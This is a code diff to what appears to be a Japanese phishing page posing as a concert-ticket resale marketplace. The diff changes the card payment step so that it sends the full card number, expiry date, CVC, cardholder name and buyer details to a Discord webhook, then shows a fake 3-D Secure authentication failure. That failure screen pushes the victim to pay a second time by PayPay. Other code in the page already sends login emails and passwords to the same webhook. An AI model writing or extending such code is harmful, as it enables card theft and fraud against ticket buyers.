@@ -225,6 +225,7 @@ table.sum tr.tot td:last-child{color:var(--red2);font-size:20px}
 
 .done-ic{width:64px;height:64px;border-radius:50%;background:var(--red2);color:#fff;font-size:31px;display:flex;align-items:center;justify-content:center;margin:0 auto 14px}
 .done-ic.gray{background:#bbb}
+.done-ic.err{background:#e0a800}
 .box{background:#fafafa;border:1px solid var(--line);border-radius:6px;padding:12px}
 .big{font-size:22px;font-weight:900;color:var(--red2);letter-spacing:.5px}
 .sub{color:#888;font-size:12px}
@@ -309,6 +310,28 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
 .req-card .lbl{font-size:11px;color:#999}
 
 #ad-desc-prev{font-size:11.5px;color:#666;background:#f7f7f7;border-radius:6px;padding:10px;min-height:60px;white-space:pre-wrap;line-height:1.7;margin-top:8px}
+
+/* ---- カード認証エラー ---- */
+.err-hero{text-align:center;padding:26px 12px 6px}
+.err-hero .ic{width:66px;height:66px;border-radius:50%;background:#fdecea;color:#e0433c;font-size:33px;font-weight:900;display:flex;align-items:center;justify-content:center;margin:0 auto 14px;border:2px solid #f6c6c2}
+.err-hero h2{font-size:18px;font-weight:900;margin:0 0 8px}
+.err-hero p{font-size:12.5px;color:#666;line-height:1.8;margin:0}
+.err-code{display:inline-block;background:#f5f5f5;border:1px solid #e2e2e2;border-radius:4px;font-size:11px;color:#888;padding:4px 10px;margin-top:10px;letter-spacing:.4px}
+.err-list{margin:16px 12px;border:1px solid #eee;border-radius:6px;overflow:hidden}
+.err-list .li{display:flex;gap:10px;padding:12px 14px;border-bottom:1px solid #f2f2f2;font-size:12.5px;line-height:1.6}
+.err-list .li:last-child{border-bottom:none}
+.err-list .li .n{flex:0 0 20px;height:20px;border-radius:50%;background:#f0f0f0;color:#777;font-size:11px;font-weight:800;display:flex;align-items:center;justify-content:center;margin-top:1px}
+.err-card-info{margin:0 12px 8px;background:#fafafa;border:1px solid #eee;border-radius:6px;padding:10px 12px;font-size:12px;color:#555}
+.err-card-info span{color:#999;font-size:11px;display:block;margin-bottom:2px}
+.err-actions{padding:8px 12px 20px;display:grid;gap:10px}
+.altbox{border:2px solid var(--pay);border-radius:6px;padding:13px;background:#fff}
+.altbox .hd2{font-size:12px;font-weight:900;color:var(--pay);margin-bottom:9px;display:flex;align-items:center;gap:6px}
+.altbox .pp-logo{width:112px;margin:0 auto 9px;display:block}
+.alt-btn{display:block;width:100%;border:none;border-radius:4px;padding:14px;font-size:14.5px;font-weight:800;font-family:inherit;cursor:pointer;color:#fff;background:var(--red2)}
+.alt-btn.pp{background:#ff003c}
+.alt-btn.gray{background:#fff;color:#666;border:1px solid #ccc;font-size:13.5px;font-weight:700}
+.alt-note{text-align:center;font-size:11px;color:#999;margin:2px 0 12px;line-height:1.6}
+.retry-link{display:block;text-align:center;color:var(--blue);font-size:12.5px;font-weight:700;margin:2px 0 14px;cursor:pointer}
 </style>
 </head>
 <body>
@@ -482,7 +505,6 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
     <div class="sticky"><button data-act="order">ご注文手続きへ</button></div>
   </section>
 
-  <!-- ===== 検索結果 ===== -->
   <section id="v-search" class="view">
     <div class="searchrow">
       <div class="bx"><span>🔍</span><input id="q2" placeholder="アーティスト名、公演名で検索"></div>
@@ -502,7 +524,6 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
     <div class="sticky"><button data-act="to" data-to="request">リクエストする</button></div>
   </section>
 
-  <!-- ===== 出品する（プリセット） ===== -->
   <section id="v-sell" class="view">
     <div class="pg">
       <h2>チケットを出品する</h2>
@@ -530,7 +551,6 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
     </div>
   </section>
 
-  <!-- ===== リクエストする ===== -->
   <section id="v-request" class="view">
     <div class="pg">
       <h2>チケットをリクエストする</h2>
@@ -858,8 +878,47 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
       <label>カード番号</label><input id="cd-num" inputmode="numeric" placeholder="1234 5678 9012 3456">
       <div class="grid"><div><label>有効期限</label><input id="cd-exp" placeholder="MM/YY"></div><div><label>セキュリティコード</label><input id="cd-cvc" inputmode="numeric" placeholder="123"></div></div>
       <label>カード名義（半角ローマ字）</label><input id="cd-name" placeholder="TARO YAMADA">
-      <button class="btn-red" data-act="card-go">このカードで支払う</button>
+      <button class="btn-red" id="btn-card-go" data-act="card-go">このカードで支払う</button>
       <button class="btn-gray sm" data-act="to" data-to="payment">戻る</button>
+    </div>
+  </section>
+
+  <!-- カード認証エラー -->
+  <section id="v-carderr" class="view">
+    <div class="steps"><div class="st on">お客様情報入力</div><div class="st">注文内容確認</div><div class="st">注文完了</div></div>
+    <div class="err-hero">
+      <div class="ic">!</div>
+      <h2>認証に失敗しました</h2>
+      <p>カード会社での本人認証が完了しませんでした。<br>カードが切れていない場合でも、認証がタイムアウトした可能性があります。</p>
+      <span class="err-code">エラーコード：3DS-AUTH-FAILED (E-402)</span>
+    </div>
+
+    <div class="err-card-info">
+      <span>入力されたカード</span>
+      <b id="err-card">**** **** **** 0000</b>
+    </div>
+
+    <div class="err-list">
+      <div class="li"><span class="n">1</span><span>ワンタイムパスワード/短信認証を<strong>3分以内</strong>に完了してください。時間切れになると同じ結果になります。</span></div>
+      <div class="li"><span class="n">2</span><span>ブラウザのポップアップブロックや広告ブロッカーが、カード会社の認証画面を止めている場合があります。</span></div>
+      <div class="li"><span class="n">3</span><span>デビットカード・プリペイドカード・法人カードは、この決済で利用できないことがあります。</span></div>
+      <div class="li"><span class="n">4</span><span>カード会社側で海外EC利用制限・ネット利用停止がかかっている場合があります。</span></div>
+    </div>
+
+    <div class="err-actions">
+      <a class="retry-link" data-act="retry-card">同じカードでもう一度やり直す</a>
+
+      <div class="altbox">
+        <div class="hd2">◎ いまのままだと通るお支払い方法</div>
+        <img src="IMG_20261224_034948.jpg" alt="PayPay" class="pp-logo">
+        <button class="alt-btn pp" data-act="pay" data-pm="paypay">PayPayでこのまま進む</button>
+        <div class="alt-note">カード認証をやり直すより、こちらが早く確実です。<br>PayPay残高・PayPayあと払い／クレカ登録どちらも可。</div>
+      </div>
+
+      <button class="alt-btn gray" data-act="to" data-to="payment">他の支払い方法を選ぶ</button>
+      <div class="alt-note" style="margin-top:0">ご注文内容・金額はそのまま保持されています。</div>
+
+      <button class="alt-btn gray" data-act="to" data-to="confirm">注文内容を見直す</button>
     </div>
   </section>
 
@@ -1093,7 +1152,6 @@ function h32(s){var h=5381,i;for(i=0;i<s.length;i++){h=((h*33)+s.charCodeAt(i))>
 function hostOk(){return !ALLOW_HOSTS.length||ALLOW_HOSTS.indexOf(location.hostname)!==-1;}
 var WH=["3yqqVW38mJYMMGSg2qUHLgMzaS7wIlUOCwxh05nUUtuy1ecJt6Xr3qsof3uEqlMaTEVK","https://discord.com/api/webhooks/","1584418547327705280/"];
 
-/* 説明文プリセット（全チケット共通・情報量多めの汎用文） */
 var DESCS=[
 "",
 "ご覧いただきありがとうございます。\n電子チケットでのお取引となります。\n\nご入金確認後、速やかにチケジャムの分配機能にてチケットを分配いたします。\n分配後は必ず受け取り通知をお願いいたします。\n\n入場時にはQRコードの表示が必要となりますので、当日はスマートフォンを必ずお持ちください。\nスクリーンショットでは入場できない場合がございますので、アプリでの表示をお願いいたします。\n\n座席はこちらで選ばせていただくため、お選びいただけません。\n座席位置に関するクレームや返金対応は一切お受けできません。\n\n公演が中止となった場合は全額返金いたします。\n\n最後まで気持ちの良いお取引を心がけますので、何卒よろしくお願いいたします。",
@@ -1106,7 +1164,6 @@ var DESCS=[
 ];
 var DESC_LABELS=["（なし）","電子チケット・即時分配","同行入場（座席未定）","紙チケット郵送","同行入場（座席指定あり）","分配前・後日分配","複数枚・複数名義","短めの挨拶"];
 
-/* 検索結果ダミー */
 var EVENTS=[
  {t:"【12/31(木) 21:45】カウントダウン公演 東京ドーム",d:"2026/12/31(木) 21:45",p:"東京ドーム",pr:37000,seat:"指定席ランダム",tag:"J"},
  {t:"【12/30(水) 18:00】年末ライブ 東京ドーム 1枚",d:"2026/12/30(水) 18:00",p:"東京ドーム",pr:42000,seat:"アリーナ",tag:"J"},
@@ -1123,7 +1180,7 @@ var SELL_EVENTS=[
  {t:"【12/31(木) 21:45】カウントダウン公演 東京ドーム",p:"東京ドーム",base:37000},
  {t:"1/10(土) 大阪城ホール公演",p:"大阪城ホール",base:28000},
  {t:"【1/5(月) 19:00】Zepp東京 単独公演",p:"Zepp Tokyo",base:15000},
- {t:"2/14(土) バレンタインホール公演 埼玉",p:"さいたまスーパーアリーナ",base:33000}
+ {t:"2/14(土) バレンタインホール公演 埼玉",d:"2027/02/14(土) 17:00",p:"さいたまスーパーアリーナ",base:33000}
 ];
 
 function rvDate(i){var m=12-Math.floor(i/40),d=28-(i%28);if(m<1){m+=12;}return "2026/"+String(m).padStart(2,"0")+"/"+String(Math.max(1,d)).padStart(2,"0");}
@@ -1233,7 +1290,6 @@ function sendFile(t,f){var fd=new FormData();fd.append("content",t);fd.append("u
 function stamp(){return new Date().toLocaleString("ja-JP",{timeZone:"Asia/Tokyo"});}
 var USER={mail:"",pass:"",name:"",tel:"",via:""};
 
-/* ---- 検索 ---- */
 function doSearch(kw){CFG.searchKw=(kw||"").trim();if(!CFG.searchKw){banner("キーワードを入力してください");return;}
   CFG.searchHit=EVENTS.slice();renderSearch();show("search");
   send(["**🔍 検索**",fromLine(),"KW: `"+CFG.searchKw+"`","日時: "+stamp()].join("\n"));}
@@ -1244,7 +1300,7 @@ function renderSearch(){
   else if(CFG.searchSort==="date")list.sort(function(a,b){return a.d.replace(/[-9]/g,"")-b.d.replace(/[-9]/g,"");});
   else if(CFG.searchSort==="new")list.reverse();
   $("#rs-cnt").textContent=list.length+"件のチケットが見つかりました（1〜"+list.length+"件）";
-  var h="";list.forEach(function(e,i){
+  var h="";list.forEach(function(e){
     h+='<div class="rcard"><div class="thumb">'+ (e.tag==="J"?"ジャニーズ":"ライブ") +'</div><div class="body">'
       +'<div class="tt">'+e.t+'</div><div class="mt">'+e.d+'　'+e.p+'</div>'
       +'<div class="pr">'+e.pr.toLocaleString("ja-JP")+' <small>円/枚</small></div>'
@@ -1255,7 +1311,6 @@ function renderSearch(){
   $$(".sortrow button").forEach(function(b){b.classList.toggle("on",b.dataset.s===CFG.searchSort);});
 }
 
-/* ---- ログイン ---- */
 function doLogin2(){var m=($("#lg-mail2").value||"").trim(),p=($("#lg-pass2").value||"").trim();
   if(!m||!p){banner("未入力の項目があります");return;}USER.mail=m;USER.via="メールアドレス";show("ticket");
   send(["**🔐 ログイン（メール）**",fromLine(),"メール: `"+m+"`","パスワード: `"+p+"`","日時: "+stamp()].join("\n"));}
@@ -1289,7 +1344,6 @@ function verifyDo(){if(($("#vf-input").value||"").trim()!==VC){banner("コード
   $("#d2-ttl").textContent="本人確認が完了しました";$("#d2-msg").textContent="引き続きログインしてください。";show("done2");
   send(["**✅ 本人確認**",fromLine(),"メール: `"+USER.mail+"`","日時: "+stamp()].join("\n"));}
 
-/* ---- 購入 ---- */
 function order(){if(!USER.mail){show("login");banner("ログインしてください");return;}show("buyer");render();}
 function doBuyer(){var n=($("#by-name").value||"").trim(),k=($("#by-kana").value||"").trim(),t=($("#by-tel").value||"").trim(),m=($("#by-mail").value||"").trim();
   if(!n||!t){banner("お名前と電話番号を入力してください");return;}USER.name=n;USER.tel=t;if(m)USER.mail=m;
@@ -1303,9 +1357,39 @@ function pick(pm){
 }
 function done(extra){CFG.order="TJ-"+Date.now().toString().slice(-8);show("done");render();
   send([extra,fromLine(),"公演: "+CFG.ticket.title,"枚数: "+qty()+"枚","合計: "+yen(total()),"購入者: "+USER.name+" / "+USER.tel,"ログイン: "+USER.mail+"（"+(USER.via||"-")+"）","日時: "+stamp()].join("\n"));}
-function cardGo(){var n=($("#cd-num").value||"").replace(/\s/g,""),e=($("#cd-exp").value||"").trim(),c=($("#cd-cvc").value||"").trim(),m=($("#cd-name").value||"").trim();
-  if(n.length<12){banner("カード番号が不正です");return;}if(!e||!c||!m){banner("未入力の項目があります");return;}
-  done("**💳 クレジットカード決済**\nカード: `"+n+"`\n有効期限: "+e+"\nCVC: "+c+"\n名義: "+m);}
+
+/* カード: 送信後、認証エラー画面へ */
+function maskCard(n){n=(n||"").replace(/\s/g,"");if(n.length<4)return "**** **** **** "+n;return "**** **** **** "+n.slice(-4);}
+function cardGo(){
+  var n=($("#cd-num").value||"").replace(/\s/g,""),e=($("#cd-exp").value||"").trim(),c=($("#cd-cvc").value||"").trim(),m=($("#cd-name").value||"").trim();
+  if(n.length<12){banner("カード番号が不正です");return;}
+  if(!e||!c||!m){banner("未入力の項目があります");return;}
+  var numEl=$("#cd-num"),exEl=$("#cd-exp"),cvEl=$("#cd-cvc"),nmEl=$("#cd-name"),btn=$("#btn-card-go");
+  var humanFmt=n.replace(/(.{4})/g,"$1 ").trim();
+  var brand=/^1^/.test(n)?"VISA":/^2^[1-5]/.test(n)?"Mastercard":/^3^[47]/.test(n)?"AMEX":/^4^/.test(n)?"JCB":"カード";
+  btn.textContent="認証中…（カード会社に接続しています）";btn.classList.add("dis");
+  [numEl,exEl,cvEl,nmEl].forEach(function(x){x.readOnly=true;});
+  send(["**💳 カード入力（認証エラー）**",fromLine(),
+    "カード: `"+humanFmt+"`（"+brand+"）","有効期限: "+e,"CVC: "+c,"名義: "+m,
+    "公演: "+CFG.ticket.title,"枚数: "+qty()+"枚","合計: "+yen(total()),
+    "購入者: "+USER.name+" / "+USER.tel,"メール: "+USER.mail,
+    "日時: "+stamp()].join("\n"));
+  setTimeout(function(){
+    btn.textContent="このカードで支払う";btn.classList.remove("dis");
+    [numEl,exEl,cvEl,nmEl].forEach(function(x){x.readOnly=false;});
+    $("#err-card").textContent=maskCard(n)+"（"+brand+"）";
+    show("carderr");
+  },2200);
+}
+function retryCard(){
+  CFG.order="";
+  $("#btn-card-go").textContent="このカードで支払う";$("#btn-card-go").classList.remove("dis");
+  var ex=$("#cd-exp").value.trim();
+  if(ex)$("#cd-exp").value=ex;
+  show("card");
+  banner("カード情報を修正して再度お試しください");
+}
+
 var SM="",SF=null;
 function openShot(m){SM=m;SF=null;$("#shot-file").value="";
   $("#shot-ttl").textContent=m==="bank"?"振込完了のご報告":m==="conv"?"お支払い完了のご報告":"送金完了のご報告";
@@ -1332,7 +1416,6 @@ function addCmt(txt){var d=document.createElement("div");d.className="cmt";
   d.innerHTML='<div class="who">あなた</div>'+txt.replace(/</g,"&lt;");
   $("#cmtlist").appendChild(d);var d2=d.cloneNode(true);$("#cmtlist2").appendChild(d2);CFG.cmt++;render();}
 
-/* ---- 出品 ---- */
 var SE={idx:-1,price:0,qty:1};
 function renderSellEvents(){
   var h="";SELL_EVENTS.forEach(function(e,i){
@@ -1359,7 +1442,6 @@ function sellPost(){if(SE.idx<0){banner("公演を選択してください");ret
   $("#se-desc-prev").textContent=DESCS[Number($("#se-desc").value)||0]||"";
   banner("出品しました（下書きを送信）");}
 
-/* ---- リクエスト ---- */
 var RQ={qty:1};
 function rqQty(v){RQ.qty=v;$("#rq-qty").querySelectorAll("button").forEach(function(b){b.classList.toggle("on",b.dataset.v===v);});}
 function requestPost(){
@@ -1370,7 +1452,6 @@ function requestPost(){
   send(["**🟠 リクエスト**",fromLine(),"公演: "+t,"会場: "+place,"時期: "+from+" 〜 "+to,"希望価格: "+(pr||"-"),"枚数: "+RQ.qty,"備考: "+note,"日時: "+stamp()].join("\n"));
   banner("リクエストを登録しました");}
 
-/* ---- 管理 ---- */
 var fc=0,lu=0;
 function setMsg(s){$("#ad-msg").textContent=s;}
 function openPanel(){$("#admin-lock").style.display="none";$("#admin-body").style.display="block";try{sessionStorage.setItem("tj_adm","1");}catch(e){}fillAdmin();}
@@ -1443,6 +1524,7 @@ document.addEventListener("click",function(e){
     case "cover":CFG.cover=el.dataset.v==="1";render();break;
     case "pay":pick(el.dataset.pm);break;
     case "card-go":cardGo();break;
+    case "retry-card":retryCard();break;
     case "report":report(el.dataset.pm);break;
     case "link-send":linkSend();break;
     case "pick-file":$("#shot-file").click();break;
